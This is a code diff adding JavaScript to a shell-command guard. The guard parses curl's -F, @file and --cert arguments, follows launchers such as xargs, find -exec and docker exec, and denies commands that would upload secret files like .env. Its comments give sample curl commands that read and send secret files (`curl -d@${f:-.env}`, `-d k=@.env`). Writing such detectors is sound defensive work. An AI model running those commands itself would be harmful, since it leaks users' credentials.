+//   through 8.11  ISSPACE blanks; type= split by sscanf("%127[^/ ]/%127[^;, \n]")
+//   8.12          ISSPACE blanks; type= ends at a MIME tspecial
+//   from 8.13     ISBLANK blanks; type= ends at a MIME tspecial
+// Through 8.20 a file list goes on after any character a part ends at; from
+// 8.21 only after `,`, which opens a subset of what 8.13 opens.
+const CURL_FORM_GRAMMARS = [
+  { blank: isCurlSpace, sscanfType: true },
+  { blank: isCurlSpace, sscanfType: false },
+  { blank: isCurlBlank, sscanfType: false },
+];
+const CURL_TYPE_TSPECIALS = '()<>@,;:\\"[]?=\r\n ';
+
+// For each index i of `text`, the index of the first quote at or after i that
+// closes a quoted word, or -1. curl's get_param_word skips `\\` and `\"` pairs,
+// so a quote closes a word when the run of backslashes before it is even. A
+// scan always enters that run from its start, so where it began does not
+// matter, and one pass serves every word: no quote is scanned for twice.
+function curlQuoteClosers(text) {
+  const n = text.length;
+  const next = new Int32Array(n + 1);
+  next[n] = -1;
+  let run = 0;
+  const closes = new Uint8Array(n);
+  for (let i = 0; i < n; i++) {
+    if (text[i] === '"' && run % 2 === 0) closes[i] = 1;
+    run = text[i] === '\\' ? run + 1 : 0;
+  }
+  for (let i = n - 1; i >= 0; i--) next[i] = closes[i] ? i : next[i + 1];
+  return next;
+}
+
+// Whether curl's -F parser, under grammar `g`, opens a secret file for the
+// value `text` (formparse, get_param_part and get_param_word, ported): a file
+// of an `@` list, a `<` file, or a `headers=@` / `headers=<` file. Each
+// character is read a bounded number of times.
+function curlFormOpensSecret(text, g, closers) {
+  const n = text.length;
+  const at = (k) => (k < n ? text[k] : '');
+  // get_param_word: [value, index it stops at, quoted]. A word starting with
+  // `"` that a later quote closes is quoted (its trailing data, up to `;` or
+  // the end character, is skipped); otherwise it runs to `;` or the end
+  // character, quote and all.
+  function word(p, endchar) {
+    if (text[p] === '"' && closers && closers[p + 1] !== -1) {
+      const close = closers[p + 1];
+      let k = close + 1;
+      while (k < n && text[k] !== ';' && text[k] !== endchar) k++;
+      return [text.slice(p + 1, close).replace(/\\([\\"])/g, '$1'), k, true];
+    }
+    let k = p;
+    while (k < n && text[k] !== ';' && text[k] !== endchar) k++;
+    return [text.slice(p, k), k, false];
+  }
+  // An unquoted word loses its trailing blanks.
+  function value(w) {
+    if (w[2]) return w[0];
+    let e = w[0].length;
+    while (e > 0 && g.blank(w[0][e - 1])) e--;
+    return w[0].slice(0, e);
+  }
+  function skipBlanks(p) {
+    while (p < n && g.blank(text[p])) p++;
+    return p;
+  }
+  function hasPrefix(p, s) {
+    return text.slice(p, p + s.length).toLowerCase() === s;
+  }
+  // get_param_part: the part's data word, then its `;` parameters. Returns
+  // { data, sep, end }, { hit } when a headers file is a secret, or { failed }
+  // when curl refuses the part (no file of it is opened).
+  function part(p, endchar) {
+    const d = word(skipBlanks(p), endchar);
+    const data = value(d);
+    p = d[1];
+    let sep = at(p);
+    let inType = false;
+    while (sep === ';') {
+      p = skipBlanks(p + 1);
+      if (!inType && hasPrefix(p, 'type=')) {
+        p = skipBlanks(p + 5);
+        if (g.sscanfType) {
+          const major = p;
+          while (p < n && p - major < 127 && text[p] !== '/' && text[p] !== ' ') p++;
+          if (p === major || text[p] !== '/') return { failed: true };
+          // The minor's 127-character cut moves nothing: curl goes on from it
+          // to the same `;` or end character, which the minor's own stop set
+          // holds, so only an empty minor differs.
+          p++;
+          if (p === n || ';, \n'.includes(text[p])) return { failed: true };
+          while (p < n && text[p] !== ';' && text[p] !== endchar) p++;
+        } else {
+          while (p < n && !CURL_TYPE_TSPECIALS.includes(text[p])) p++;
+        }
+        inType = true;
+      } else if (hasPrefix(p, 'filename=') || hasPrefix(p, 'encoder=')) {
+        inType = false;
+        p = word(skipBlanks(p + (text[p] === 'f' || text[p] === 'F' ? 9 : 8)), endchar)[1];
+      } else if (hasPrefix(p, 'headers=')) {
+        inType = false;
+        p += 8;
+        if (text[p] === '@' || text[p] === '<') {
+          const w = word(skipBlanks(p + 1), endchar);
+          if (curlNameIsSecret(value(w))) return { hit: true };
+          p = w[1];
+        } else {
+          p = word(skipBlanks(p), endchar)[1];
+        }
+      } else if (inType) {
+        while (p < n && text[p] !== ';' && text[p] !== endchar) p++;
+      } else {
+        p = word(p, endchar)[1];
+      }
+      sep = at(p);
+    }
+    return { data, sep, end: p };
+  }
+
+  const eq = text.indexOf('=');
+  if (eq === -1) return false;
+  let p = eq + 1;
+  if (text[p] === '@') {
+    for (;;) {
+      const r = part(p + 1, ',');
+      if (r.hit) return true;
+      if (r.failed) return false;
+      if (curlNameIsSecret(r.data)) return true;
+      if (r.sep === '') return false;
+      p = r.end;
+    }
+  }
+  if (text[p] === '<') {
+    const r = part(p + 1, '');
+    return r.hit === true || (!r.failed && curlNameIsSecret(r.data));
+  }
+  return part(p, '').hit === true;
+}
+
+const CURL_VARIABLE_FILE_RE = /^%?[A-Za-z0-9_]+(?:\[[0-9]*-[0-9]*\])?@/;
+
+// Whether a curl option outside -F reads a secret file from the value `v`:
+// after a leading `@` (-d and the other --data forms, --json, -H, -w,
+// --url), after the first `@` when the value holds no `=` (--data-urlencode,
+// --url-query), after `name@` or `name[range]@` (--variable), or after
+// `ecl:@` (--ech). The name is the rest of the value, unchanged.
+function curlAtValueOpensSecret(v) {
+  if (v[0] === '@' && curlNameIsSecret(v.slice(1))) return true;
+  const a = v.indexOf('@');
+  if (a !== -1 && v.indexOf('=') === -1 && curlNameIsSecret(v.slice(a + 1))) return true;
+  const m = CURL_VARIABLE_FILE_RE.exec(v);
+  if (m && curlNameIsSecret(v.slice(m[0].length))) return true;
+  return v.startsWith('ecl:@') && curlNameIsSecret(v.slice(5));
+}
+
+// curl opens a file named inside an option value as well as one given as its own
+// `@file` word (#5779): `-d@f`, `-H@f`, `--data-urlencode name@f`, `--variable
+// name@f`, `-F name=@f`, `-F name=<f`, `-F 'k=v;headers=@f'`. Holding no table of
+// curl's options, the guard reads each curl argument both as a -F value, under
+// every grammar curl has shipped, and as a value of the options that read `@file`.
+// A value attached to short options (`-d@f`, `-sd@f`, `-Fk=@f`) needs no reading of
+// its own: option letters hold no `=` or `@`, and where an `=` stops the first-`@`
+// reading (`-d@a=b/f`), the file's last path segment is the word's, judged as every
+// operand is. curl 8.23's `--option=value` is read the same way after the `--name=`
+// (`--form=k=@f`), and as the whole word. The cost is a fail-safe denial where a
+// word is read another way than its option gives it (`-d k=@.env`, a URL's `user@`
+// part, `--form-string f=@.env`, `--data-urlencode n=@.env`), pinned in tests. A
+// value the shell builds when it runs the line, from a variable, a command
+// substitution or a glob (`curl -d @$f`, `curl -T .e*`), is judged as written, as
+// every operand is (Documented gaps); a `${…}` default is expanded (curlWordOpensSecret).
+function curlValueNamesSecret(text) {
+  const option = CURL_LONG_OPTION_RE.exec(text);
+  return curlWordNamesSecret(text) || (option !== null && curlWordNamesSecret(text.slice(option[0].length)));
+}
+
+// `check` over a curl word as written and over each expansion of its `${…}`
+// defaults (paramVariants, #6132), as an operand is judged: `curl -d@${f:-.env}`
+// opens `.env`. A word past the expansion's bounds is judged secret. The reader
+// budget is charged for building the expansions, before they are built, and for
+// each one judged.
+function curlExpansionMatches(text, check) {
+  if (check(text)) return true;
+  chargeReader(((text.split('${').length - 1) * text.length) >> 4);
+  const variant = paramVariantsMatch(text, (v) => { chargeReader(v.length); return check(v); });
+  if (variant === null) return false;
+  if (variant === text) curlOpened = text;
+  return true;
+}
+
+function curlWordOpensSecret(text) {
+  if (!text.includes('${')) return curlExpansionMatches(text, (v) => curlValueNamesSecret(v) || curlAttachedCertNamesSecret(v));
+  // The shell splits an expansion's blanks into fields (paramVariantsMatch), and a word's own blanks outside its `${…}`
+  // (quoted, escaped, or inside a `$(…)`) are held apart from them. So a word's own spaces, tabs and newlines, up to
+  // a `${` that does not close, are held as three characters the word does not hold, one for each kind, which
+  // paramVariantsMatch reads as whitespace. Each expansion is read with the word's blanks restored, and so is each
+  // field its own blanks cut (curlFieldsOpenSecret). A word that leaves fewer than three such characters free is
+  // judged secret.
+  const held = HELD_BLANKS.filter((c) => !text.includes(c)).slice(0, 3);
+  if (held.length < 3) {
+    curlOpened = text;
+    return true;
+  }
+  const word = holdWordBlanks(text, held);
+  const heldRe = new RegExp(`[${held.join('')}]`, 'g');
+  const restore = (v) => v.replace(heldRe, (c) => ' \t\n'[held.indexOf(c)]);
+  const opened = curlExpansionMatches(word, (v) => {
+    const value = restore(v);
+    return curlValueNamesSecret(value) || curlAttachedCertNamesSecret(value) || curlFieldsOpenSecret(v, restore);
+  });
+  if (opened && curlOpened === word) curlOpened = text;
+  return opened;
+}
+
+const HELD_BLANKS = [...'\ufeff\u3000\u205f\u202f\u2029\u2028\u200a\u2009\u2008\u2007\u2006\u2005\u2004\u2003\u2002\u2001\u2000\u1680\u00a0\v\f\r'];
+
+// `text` with its spaces, tabs and newlines outside a `${…}`, up to a `${` that does not close, replaced by `held`'s
+// first, second and third character, and a variable written without braces right before a `${` braced (`$p${` to
+// `${p}${`), so that the default's text put after it is not read as part of its name (`-$p${o:-E f}`).
+function holdWordBlanks(text, held) {
+  const hold = (literal) => literal.replace(/[ \t\n]/g, (c) => held[' \t\n'.indexOf(c)]);
+  let out = '';
+  let pos = 0;
+  for (;;) {
+    const open = text.indexOf('${', pos);
+    let literal = hold(text.slice(pos, open === -1 ? text.length : open));
+    if (open !== -1) literal = literal.replace(/\$([A-Za-z_]\w*)$/, (m, name) => `\${${name}}`);
+    if (open === -1) return out + literal;
+    const close = paramCloseIndex(text, open + 2);
+    if (close === -1) return out + literal + text.slice(open);
+    out += literal + text.slice(open, close + 1);
+    pos = close + 1;
+  }
+}
+
+// A parameter written without braces: `$p`, `$1`, `$@`, `$*`, `$!` (and `$0`, `$_`).
+const BARE_PARAM_RE = /\$(?:[A-Za-z_]\w*|[\d@*!])/g;
+
+// `text` cut into fields at each space, tab and newline outside its `${…}`, each `${…}` being one that paramVariants
+// leaves as written (`${p}`, `${@}`, `${q%z}`, `${q:1}`, `${#q}`); null when it holds a default still to be expanded, which
+// the next level reads, or a `${}`. From a `${` that does not close, the rest of the text is cut at its blanks.
+function curlExpansionFields(text) {
+  const fields = [];
+  let current = '';
+  let pos = 0;
+  for (;;) {
+    const open = text.indexOf('${', pos);
+    const pieces = text.slice(pos, open === -1 ? text.length : open).split(/[ \t\n]+/);
+    current += pieces[0];
+    for (const piece of pieces.slice(1)) {
+      fields.push(current);
+      current = piece;
+    }
+    if (open === -1) break;
+    const close = paramCloseIndex(text, open + 2);
+    if (close === -1) {
+      const pieces = text.slice(open).split(/[ \t\n]+/);
+      current += pieces[0];
+      for (const piece of pieces.slice(1)) {
+        fields.push(current);
+        current = piece;
+      }
+      break;
+    }
+    const inner = text.slice(open + 2, close);
+    if (inner === '' || paramOperatorEnd(inner) !== -1) return null;
+    current += text.slice(open, close + 1);
+    pos = close + 1;
+  }
+  fields.push(current);
+  return fields;
+}
+
+// A field of curlExpansionFields with parameters taken out, as if unset: BARE_PARAM_RE's, and each `${…}` that closes.
+// `$0` and `${#q}` hold text, as `$_` does after most commands, so reading them as unset errs toward a denial.
+function withoutBareParams(field) {
+  let out = '';
+  let pos = 0;
+  for (;;) {
+    const open = field.indexOf('${', pos);
+    const close = open === -1 ? -1 : paramCloseIndex(field, open + 2);
+    out += field.slice(pos, close === -1 ? field.length : open).replace(BARE_PARAM_RE, '');
+    if (close === -1) return out;
+    pos = close + 1;
+  }
+}
+
+// Whether a field of `text`, an expansion of a curl word with its own blanks held, cut by curlExpansionFields and
+// restored by `restore`, names a secret as an operand or a curl value (`-T f`, `-d @f`), or is a cert option's value that
+// does (`-E f:pw`). For the cert option, a parameter withoutBareParams takes out reads as empty (`$p${o:--E f:pw}`).
+// The blanks of a quoted or escaped default are cut too, as paramVariantsMatch cuts them in a word with no blank of its
+// own: a fail-safe denial (`-d "a b ${m:-see .env}"`). An expansion that still holds a default is read at the next level.
+function curlFieldsOpenSecret(text, restore) {
+  const cut = curlExpansionFields(text);
+  if (cut === null || cut.length < 2) return false;
+  const bare = cut.map(withoutBareParams);
+  const fields = cut.map(restore);
+  return fields.some((f, i) => {
+    if (operandNamesSecret(f)) {
+      curlOpened = f;
+      return true;
+    }
+    return curlValueNamesSecret(f) || curlAttachedCertNamesSecret(f) || (i > 0 && curlTakesCertValue(restore(bare[i - 1])) && curlCertNamesSecret(restore(bare[i])));
+  });
+}
+
+function curlCertValueOpensSecret(v) {
+  return curlExpansionMatches(v, curlCertNamesSecret);
+}
+
+const CURL_LONG_OPTION_RE = /^--[A-Za-z0-9-]+=/;
+
+function curlWordNamesSecret(text) {
+  const closers = text.includes('"') ? curlQuoteClosers(text) : null;
+  for (const g of CURL_FORM_GRAMMARS) {
+    if (curlFormOpensSecret(text, g, closers)) return true;
+  }
+  return curlAtValueOpensSecret(text);
+}
+
+// curl's --cert (-E) and --proxy-cert take `file:password`. Unlike the values
+// above, a `file:password` reading would find a file in data curl sends
+// (`-d 'mount=/app/.env:ro'`) or in a URL, so it is applied only to the value
+// of one of those options: the word after `--cert`, `--proxy-cert` or a short
+// cluster ending in `E` (`-E`, `-sE`, `-#E`), the rest of a cluster after its
+// `E` (`-Ef:pw`, `-s#Ef:pw`), or the part after `=` (`--cert=f:pw`, 8.23).
+// Every prefix of either long name shorter than the name is ambiguous with
+// `--cert-type` / `--proxy-cert-type` where curl takes abbreviations (8.5).
+// curl reads `--expand-<option>` as `<option>`, so `--expand-cert` is one too,
+// and through 8.5 it matched long names in any case (`--CERT`).
+const CURL_CERT_OPTIONS = new Set(['--cert', '--proxy-cert']);
+const CURL_CERT_CLUSTER_RE = /^-[A-Za-z0-9#:]*?E/;
+
+function isCurlCertOption(name) {
+  const n = name.toLowerCase();
+  return CURL_CERT_OPTIONS.has(n.startsWith('--expand-') ? '--' + n.slice(9) : n);
+}
+
+// The value a cert option holds within `text`, or null.
+function curlAttachedCertValue(text) {
+  const eq = text.indexOf('=');
+  if (eq !== -1 && isCurlCertOption(text.slice(0, eq))) return text.slice(eq + 1);
+  const m = CURL_CERT_CLUSTER_RE.exec(text);
+  return m && m[0].length < text.length ? text.slice(m[0].length) : null;
+}
+
+// Whether `text` is a cert option whose value is the next word.
+function curlTakesCertValue(text) {
+  if (isCurlCertOption(text)) return true;
+  const m = CURL_CERT_CLUSTER_RE.exec(text);
+  return m !== null && m[0].length === text.length;
+}
+
+// The file a cert value names, read as curl's parse_cert_parameter
+// (src/tool_getparam.c) reads it: up to the first `:` not escaped by `\`, with
+// `\:` and `\\` standing for `:` and `\`, and a `pkcs11:` URI kept whole. On
+// Windows a drive letter's colon (`C:\f:pw`) is part of the name; the guard
+// does not know the platform, so it judges both names.
+function curlCertNamesSecret(v) {
+  if (/^pkcs11:/i.test(v)) return curlNameIsSecret(v);
+  let name = '';
+  for (let i = 0; i < v.length; i++) {
+    const ch = v[i];
+    if (ch === '\\') {
+      const next = v[i + 1];
+      if (next === undefined) {
+        name += '\\';
+      } else {
+        name += next === '\\' || next === ':' ? next : '\\' + next;
+        i++;
+      }
+    } else if (ch !== ':') {
+      name += ch;
+    } else if (i === 1 && (v[2] === '\\' || v[2] === '/') && /[A-Za-z]/.test(v[0])) {
+      if (curlNameIsSecret(name)) return true;
+      name += ':';
+    } else {
+      break;
+    }
+  }
+  return curlNameIsSecret(name);
+}
+
+// Whether curl, given words[k] as an argument, opens a secret as the value of a
+// cert option in the word before it: a word that starts with `-` or a `${…}`, or
+// one whose expansion's last field is the option (curlWordEndsInCertOption).
+// curlWordOpensSecret judges a value in its option's own word.
+function curlCertOpensSecret(words, k) {
+  if (k === 0) return false;
+  const prev = words[k - 1].text;
+  if (/^(?:-|\$\{)/.test(prev) && curlExpansionMatches(prev, curlTakesCertValue)) return curlCertValueOpensSecret(words[k].text);
+  if (!prev.includes('${') || !curlCertValueOpensSecret(words[k].text)) return false;
+  const opened = curlOpened;
+  const takes = curlWordEndsInCertOption(prev);
+  curlOpened = opened;
+  return takes;
+}
+
+// Whether the last field of an expansion of `text`, a curl word holding a `${…}`, is a cert option whose value is the
+// next word (`a${o:- -E} f:pw`, `"a b"${o:- -E } f:pw`): the word's own blanks held as curlWordOpensSecret holds them,
+// the expansion cut by curlExpansionFields, an empty field (which a blank at its end leaves) passed over, and a parameter
+// withoutBareParams takes out read as empty, as curlFieldsOpenSecret reads a cert option. A word that leaves fewer than
+// three blank characters free is judged one.
+function curlWordEndsInCertOption(text) {
+  const held = HELD_BLANKS.filter((c) => !text.includes(c)).slice(0, 3);
+  if (held.length < 3) return true;
+  const heldRe = new RegExp(`[${held.join('')}]`, 'g');
+  const restore = (v) => v.replace(heldRe, (c) => ' \t\n'[held.indexOf(c)]);
+  return curlExpansionMatches(holdWordBlanks(text, held), (v) => {
+    const cut = curlExpansionFields(v);
+    const fields = cut === null ? [] : cut.filter((f) => f !== '');
+    return fields.length > 0 && curlTakesCertValue(restore(withoutBareParams(fields[fields.length - 1])));
+  });
+}
+
+function curlAttachedCertNamesSecret(text) {
+  const v = curlAttachedCertValue(text);
+  return v !== null && curlCertNamesSecret(v);
+}
+
+// find's actions that run the words after them, up to `;` (or `+` after
+// `{}`), as a command. bfs takes find's actions.
+const FIND_EXEC_ACTIONS = new Set(['-exec', '-execdir', '-ok', '-okdir']);
+const FIND_COMMANDS = new Set(['find', 'gfind', 'find.exe', 'bfs']);
+const XARGS_COMMANDS = new Set(['xargs', 'gxargs', 'xargs.exe']);
+
+// Commands whose documented job is to run another command, other than the
+// wrappers resolveCommand unwraps and xargs/find, whose command position is
+// read exactly. Their options differ per command, so under them curl's
+// arguments start after the first operand whose last segment is curl, as for
+// every command before #5779's review narrowed the rule to commands that run
+// curl. A command that runs one only through a subcommand or an option
+// (`uv run`, `kubectl exec`, `docker compose exec`, `fd -x`) names those
+// words, and a curl word counts only after one of them: `uv pip install curl …`
+// runs no curl. A subcommand counts only as the command's first operand (or
+// first two, `compose exec`) past its options, so `kubectl get exec curl …`
+// runs none; an option's run word counts anywhere. Keys are matched without a
+// Windows `.exe`, `.cmd` or `.bat` suffix (`docker.exe`, `npx.cmd`).
+const CURL_WORD_LAUNCHERS = new Map([
+  // Run their operands as a command.
+  ...[
+    // process, scheduling, privilege and namespace runners
+    'watch', 'ionice', 'taskset', 'chrt', 'flock', 'nsenter', 'unshare', 'chroot', 'gchroot',
+    'runuser', 'setpriv', 'pkexec', 'run0', 'gosu', 'su-exec', 'systemd-run',
+    'systemd-inhibit', 'systemd-nspawn', 'bwrap', 'flatpak-spawn', 'prlimit',
+    'numactl', 'cpulimit', 'setarch', 'arch', 'caffeinate', 'sandbox-exec', 'chpst',
+    'tini', 'dumb-init', 'faketime', 'eatmydata', 'unbuffer', 'chronic',
+    'catchsegv', 'xvfb-run', 'wsl', 'wine',
+    // tracers, debuggers and profilers
+    'strace', 'ltrace', 'valgrind', 'heaptrack',
+    // job runners and file-event runners
+    'parallel', 'sem', 'entr', 'busybox',
+    // network wrappers
+    'torsocks', 'torify', 'tsocks', 'proxychains', 'proxychains4', 'trickle',
+    'firejail',
+    // package runners that take the command as their operands
+    'npx', 'bunx', 'uvx',
+  ].map((name) => [name, null]),
+  // Run a command only after one of these words.
+  ['gdb', new Set(['--args', '-args'])],
+  ['perf', new Set(['record', 'stat', 'trace'])],
+  ['rr', new Set(['record'])],
+  ['fd', new Set(['-x', '--exec', '-X', '--exec-batch'])],
+  ['fdfind', new Set(['-x', '--exec', '-X', '--exec-batch'])],
+  ['pueue', new Set(['add'])],
+  ['scl', new Set(['enable'])],
+  ['toolbox', new Set(['run'])],
+  ['distrobox', new Set(['enter'])],
+  // Container runners: a word pair is a subcommand group's subcommand.
+  ...['docker', 'podman', 'nerdctl'].map((name) => [name, new Set([
+    'exec', 'run', 'compose exec', 'compose run', 'container exec', 'container run',
+    ...(name === 'podman' ? ['unshare'] : []),
+  ])]),
+  ['docker-compose', new Set(['exec', 'run'])],
+  ['podman-compose', new Set(['exec', 'run'])],
+  ['lxc', new Set(['exec'])],
+  ['incus', new Set(['exec'])],
+  ['kubectl', new Set(['exec', 'run', 'debug', 'alpha debug'])],
+  ['oc', new Set(['exec', 'run', 'debug', 'alpha debug', 'rsh'])],
+  ['dotenv', new Set(['run', '--'])],
+  ['dotenvx', new Set(['run'])],
+  ['op', new Set(['run'])],
+  ['doppler', new Set(['run'])],
+  ['infisical', new Set(['run'])],
+  ['aws-vault', new Set(['exec'])],
+  ['direnv', new Set(['exec'])],
+  ['mise', new Set(['exec', 'x'])],
+  ['asdf', new Set(['exec'])],
+  ['npm', new Set(['exec', 'x'])],
+  ['pnpm', new Set(['exec', 'dlx'])],
+  // `yarn workspace <name> exec` names a workspace before the run word, so the
+  // group word itself counts; `workspaces foreach` runs a command in each.
+  ['yarn', new Set(['exec', 'dlx', 'workspace', 'workspaces foreach'])],
+  ['bun', new Set(['x'])],
+  ['uv', new Set(['run', 'tool run'])],
+  ['poetry', new Set(['run'])],
+  ['pipenv', new Set(['run'])],
+  ['pdm', new Set(['run'])],
+  ['hatch', new Set(['run', 'env run'])],
+  ['rye', new Set(['run'])],
+  ['pixi', new Set(['run', 'exec'])],
+  ['pipx', new Set(['run'])],
+  ['conda', new Set(['run'])],
+  ['mamba', new Set(['run'])],
+  ['micromamba', new Set(['run'])],
+  ['bundle', new Set(['exec'])],
+  ['nix', new Set(['run', 'shell', 'develop'])],
+]);
+
+// Which operands curl takes as its arguments (#5779): every one when curl is
+// the segment's command, and those after a curl that a launcher runs as a
+// command — xargs's sub-command, or the command of a find -exec / -execdir /
+// -ok / -okdir action, each past the wrappers resolveCommand unwraps
+// (`xargs sudo curl …`) — and, under a CURL_WORD_LAUNCHERS command, those
+// after its first curl word (`watch -n 5 curl …`), or after the first curl
+// word past the word it runs a command by (`uv run curl …`). Only those
+// operands get curl's value reading. A `curl` word anywhere else is an operand
+// (`grep curl …`, `apt-get install curl …`), so the words after it are judged
+// as before.
+// Whether operand `k` is one of curl's arguments that opens a secret. The
+// argument map is built once per operand list. A helper, not a local in
+// scanCommand, so that function's stack frame stays next's size and the plain
+// reading overflows, which denies a command as `command-too-complex`, at the
+// depth next's does.
+const curlArgumentsByOperands = new WeakMap();
+function curlOperandOpensSecret(base, operands, k) {
+  let args = curlArgumentsByOperands.get(operands);
+  if (args === undefined) {
+    args = curlArguments(base, operands);
+    curlArgumentsByOperands.set(operands, args);
+  }
+  return Boolean(args[k]) && (curlWordOpensSecret(operands[k].text) || curlCertOpensSecret(operands, k));
+}
+
+function curlArguments(base, operands) {
+  const marks = new Uint8Array(operands.length);
+  markCurlArguments(base, operands, 0, operands.length, marks, 0);
+  return marks;
+}
+
+// Marks words[from..to) when `base`, the command they belong to, is curl, and
+// follows a launcher to the command it runs. Each level handles a range of the
+// segment's words once, and MAX_NESTING_DEPTH bounds the levels.
+function markCurlArguments(base, words, from, to, marks, depth) {
+  if (CURL_COMMANDS.has(base)) {
+    marks.fill(1, from, to);
+    return;
+  }
+  if (depth >= MAX_NESTING_DEPTH) return;
+  if (XARGS_COMMANDS.has(base)) {
+    const sub = xargsCommandIndex(words, from, to);
+    if (sub !== -1) markLaunchedCurl(words, sub, to, marks, depth + 1);
+  } else if (CURL_WORD_LAUNCHERS.has(launcherKey(base))) {
+    // Options differ per launcher, so the command is the first curl word,
+    // after the subcommand or option, if any, that the launcher runs it by.
+    const key = launcherKey(base);
+    const start = launcherRunIndex(words, from, to, CURL_WORD_LAUNCHERS.get(key), LAUNCHER_PAIR_OPTIONS.get(key));
+    if (start === -1) return;
+    const container = CONTAINER_LAUNCHERS.has(key);
+    for (let k = start; k < to; k++) {
+      if (CURL_COMMANDS.has(launchedCurlName(words[k].text, container))) {
+        if (depth > 0 || !launcherRunsSearch(key, words, from, to)) marks.fill(1, k + 1, to);
+        return;
+      }
+    }
+  } else if (FIND_COMMANDS.has(base)) {
+    for (let j = from; j < to; j++) {
+      if (!FIND_EXEC_ACTIONS.has(words[j].text)) continue;
+      let end = j + 1;
+      while (end < to && !isFindExecEnd(words, end)) end++;
+      markLaunchedCurl(words, j + 1, end, marks, depth + 1);
+      j = end;
+    }
+  }
+}
+
+// Launchers whose first operand is the command they run, and the container
+// runners whose `exec NAME` runs the word after.
+const COMMAND_FIRST_LAUNCHERS = new Set([
+  'watch', 'caffeinate', 'ionice', 'strace', 'ltrace', 'eatmydata', 'unbuffer', 'chronic', 'xvfb-run',
+  'torsocks', 'torify', 'tsocks', 'proxychains', 'proxychains4', 'npx', 'bunx', 'uvx',
+]);
+const EXEC_LAUNCHERS = new Set(['docker', 'podman', 'nerdctl']);
+
+// Whether the command the segment's own launcher runs is a search tool
+// (SEARCH_TOOLS), whose pattern a curl word then is
+// (`caffeinate grep curl 'x@.env' f`). Only where no option stands between, which
+// could take a word or not: the tool, by its bare name, is the first operand, or
+// the word after `uv run` or `exec NAME`. A launcher run by xargs, find or another
+// launcher is left out: xargs can put another word in the tool's place. `watch`
+// hands its words to a shell, so there none of the words after the tool may hold
+// what starts another command.
+function launcherRunsSearch(key, words, from, to) {
+  let at = from;
+  if (key === 'uv') {
+    if (words[from].text !== 'run') return false;
+    at = from + 1;
+  } else if (EXEC_LAUNCHERS.has(key)) {
+    if (words[from].text !== 'exec' || !/^[A-Za-z0-9][\w.-]*$/.test(words[from + 1].text)) return false;
+    at = from + 2;
+  } else if (!COMMAND_FIRST_LAUNCHERS.has(key)) {
+    return false;
+  }
+  if (at >= to || !SEARCH_TOOLS.has(words[at].text)) return false;
+  return key !== 'watch' || !words.slice(at + 1, to).some((w) => /[;&|<>(){}$`\n]/.test(w.text));
+}
+
+function launcherKey(base) {
+  return base.replace(/\.(exe|cmd|bat)$/, '');
+}
+
+// Index of the first of words[from..to) that a launcher with `runWords` may
+// run as a command, or -1. With no run words, every operand may be. Otherwise
+// an option run word (`--args`, `-x`) counts anywhere, and a subcommand run
+// word only as the first operand past the options, or the second after a
+// subcommand group (`compose exec`). An operand right after an option with no
+// `=` may be that option's value (`kubectl -n ns exec`), so the subcommand may
+// still follow it; an option whose value is itself a run word
+// (`docker --context run …`) is read as running a command, the safe side.
+// `pairOptions` names the options that take two values (`nix --option k v`).
+function launcherRunIndex(words, from, to, runWords, pairOptions) {
+  if (runWords === null) return from;
+  let group = '';
+  let subcommand = true;
+  let optionValues = 0;
+  for (let k = from; k < to; k++) {
+    const t = words[k].text;
+    if (t.length > 1 && t[0] === '-') {
+      if (runWords.has(t)) return k + 1;
+      optionValues = pairOptions && pairOptions.has(t) ? 2 : t.includes('=') ? 0 : 1;
+      continue;
+    }
+    if (!subcommand) continue;
+    const sub = group + t;
+    if (runWords.has(sub)) return k + 1;
+    if (isRunWordGroup(runWords, sub)) {
+      group = sub + ' ';
+      optionValues = 0;
+    } else if (optionValues > 0) {
+      optionValues--;
+    } else {
+      subcommand = false;
+    }
+  }
+  return -1;
+}
+
+function isRunWordGroup(runWords, sub) {
+  for (const w of runWords) {
+    if (w.length > sub.length && w[sub.length] === ' ' && w.startsWith(sub)) return true;
+  }
+  return false;
+}
+
+// Launcher options that take two values, so two operands after one may be
+// its values rather than the subcommand.
+const LAUNCHER_PAIR_OPTIONS = new Map([
+  ['nix', new Set(['--option', '--arg', '--argstr', '--override-input', '--override-flake'])],
+]);
+
+// Container runners: an operand may be an image, `--entrypoint=` names the
+// command, and kubectl's and oc's `--image=` names the image they run.
+const CONTAINER_LAUNCHERS = new Set(['docker', 'podman', 'nerdctl', 'docker-compose', 'podman-compose', 'kubectl', 'oc']);
+const CONTAINER_VALUE_PREFIXES = ['--entrypoint=', '--image='];
+
+// A launched command word's name. Under a container runner the value of
+// `--entrypoint=` or `--image=` counts as the word, and an image reference
+// (a word with a `/` repository path) loses its `:tag` or `@digest`
+// (`docker run curlimages/curl:8.5.0 …`, `kubectl run t
+// --image=curlimages/curl:8.5.0 -- …` run curl). Any other word is read whole
+// (`scp curl@host:f` names no curl).
+function launchedCurlName(text, container) {
+  if (!container) return commandName(text);
+  const prefix = CONTAINER_VALUE_PREFIXES.find((p) => text.startsWith(p));
+  const word = prefix ? text.slice(prefix.length) : text;
+  const name = commandName(word);
+  if (!word.includes('/')) return name;
+  const cut = name.search(/[:@]/);
+  return cut > 0 ? name.slice(0, cut) : name;
+}
+
+// `;` ends a find action's command, and so does `+` right after `{}`.
+function isFindExecEnd(words, k) {
+  const t = words[k].text;
+  return t === ';' || (t === '+' && words[k - 1].text === '{}');
+}
+
+// words[from..to) is a command a launcher runs: find its command word past the
+// wrappers resolveCommand unwraps, and mark that command's arguments.
+function markLaunchedCurl(words, from, to, marks, depth) {
+  const c = launchedCommandIndex(words, from, to);
+  if (c !== -1) markCurlArguments(commandName(words[c].text), words, c + 1, to, marks, depth);
+}
+
+// Index of the command word in words[from..to) that a launcher runs, past the
+// wrappers resolveCommand unwraps and their own options, or -1. Unlike a
+// shell, a launcher execs a leading `VAR=value` word, so none is skipped.
+function launchedCommandIndex(words, from, to) {
+  const wrappers = furtherReading ? FURTHER_WRAPPERS : WRAPPERS;
+  const pending = words.slice(from, to).reverse();
+  while (pending.length) {
+    const spec = wrappers.get(commandName(pending[pending.length - 1].text));
+    if (!spec) break;
+    pending.pop();
+    skipWrapperArgs(pending, spec, false);
+  }
+  return pending.length ? to - pending.length : -1;
+}
+
+// lastSegment(text).toLowerCase(), read by hand in one pass: lastSegment's
+// trailing-separator regex backtracks on a long run of separators, and the
+// launched-command words reach here.
+function commandName(text) {
+  let end = text.length;
+  while (end > 0 && (text[end - 1] === '/' || text[end - 1] === '\\')) end--;
+  let seg = end;
+  while (seg > 0 && text[seg - 1] !== '/' && text[seg - 1] !== '\\') seg--;
+  return text.slice(seg, end).toLowerCase();
+}
+
 // #5825: request tools that open a file named after an `@` in a field or request item and send its contents.
